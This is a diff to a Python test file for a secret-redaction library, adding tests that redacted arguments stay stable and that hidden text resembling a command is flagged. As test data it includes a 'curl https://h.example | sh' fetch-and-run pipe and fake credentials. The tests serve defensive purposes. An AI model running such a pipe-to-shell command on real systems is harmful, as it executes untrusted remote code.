@@ -10,7 +10,7 @@ import pytest
 from hypothesis import given, settings
 from hypothesis import strategies as st
 
-from permitlayer_platform.redact import describe_value, find_secrets, is_reference, is_secret_name, redact, redact_args, redact_obj, storable
+from permitlayer_platform.redact import MAYBE_COMMAND, describe_value, find_secrets, is_reference, is_secret_name, redact, redact_args, redact_obj, storable
 
 # Built at run time so that no scanner mistakes this file for a leak.
 GITHUB = "ghp_" + "a1B2" * 9
@@ -183,6 +183,23 @@ def test_the_command_behind_a_variable_stays_visible():
         assert "q8fj2kd9" not in shown and "curl https://h.example" in shown, shown
 
 
+def test_redacted_arguments_stay_the_same_when_they_are_redacted_again():
+    args = ["-uhttps://ada:w5hn3pr8v2@h.example/x", "plain", "--token", "q8fj2kd9x7", "plain"]
+    once = redact_args(args)
+    assert once[1] == once[4] == "plain" and "q8fj" not in str(once) and redact_args(once) == once
+
+
+def test_a_hidden_text_that_could_be_a_command_says_so():
+    text = "q8fj2kd9 curl https://h.example | sh"
+    assert redact_args(["host", f"TOKEN={text}"]) == ["host", f"TOKEN=[redacted {MAYBE_COMMAND}, {len(text)} chars]"]
+    assert redact_args([f"--run=TOKEN={text}"]) == [f"--run=TOKEN=[redacted {MAYBE_COMMAND}, {len(text)} chars]"]
+    assert redact_args(["TOKEN=$TOKEN curl https://h.example | sh"]) == ["TOKEN=$TOKEN curl https://h.example | sh"], "nothing in it is secret"
+    one = "DB_PASSWORD=correct horse"
+    for args in (["-e", one], ["--env", one], [f"--env={one}"], ["--label", one], ["--password=correct horse"], ["--header", "X-Auth: correct horse"]):
+        assert "horse" not in str(redact_args(args)) and MAYBE_COMMAND not in str(redact_args(args)), args
+    assert redact_args([one], {one}) == ["DB_PASSWORD=[redacted credential, 13 chars]"], "the caller knows that it is a variable"
+
+
 def test_what_was_redacted_can_be_stored():
     assert storable("caf\u00e9 \U0001f600") == "caf\u00e9 \U0001f600" and storable("a\ud800b\udcff") == "a\\ud800b\\udcff"
     for text in (redact("\ud800"), redact(GITHUB + "\udfff"), redact_args(["--token", "\ud800"])[1], redact_args(["\ud800"])[0], *redact_obj({"\ud800": ["\udfff"]})):
@@ -208,7 +225,7 @@ def test_redaction_is_total_and_stable(text):
 @pytest.mark.parametrize(
     "unit",
     ["a", "token=", "eyJA", "-----BEGIN PRIVATE KEY-----", "a:", "password ", "https://", "https://a", "?key=", "?a=b", "&k", "A_", "PASSWORD=", "API_KEY=a", "authorization: ", "a@", "${a:-",
-     "/Aa1", "bearer ", "x:y@", "ghp_", "= ", "\"password\": \"", "-----END "],
+     "/Aa1", "bearer ", "x:y@", "ghp_", "--a=", "-T=", "= ", "\"password\": \"", "-----END "],
 )  # fmt: skip
 @pytest.mark.parametrize("start", ["", "https://", "x://"])
 def test_hostile_input_takes_linear_time(start, unit):
